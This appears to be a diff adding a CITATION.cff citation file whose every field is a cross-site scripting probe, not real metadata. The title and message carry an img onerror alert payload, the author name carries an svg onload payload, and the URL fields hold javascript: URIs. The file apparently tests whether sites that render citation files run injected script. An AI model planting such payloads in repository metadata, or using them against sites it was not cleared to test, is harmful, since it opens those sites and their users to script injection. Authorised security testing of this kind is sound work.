@@ -1,0 +1,8 @@
+cff-version: 1.2.0
+message: "bbx80 <img src=x onerror=alert(1)>"
+title: "bbx80 <img src=x onerror=alert(1)>"
+url: "javascript:alert(1)"
+repository-code: "javascript:alert(1)"
+authors:
+  - family-names: "bbx80<svg onload=alert(1)>"
+    given-names: x
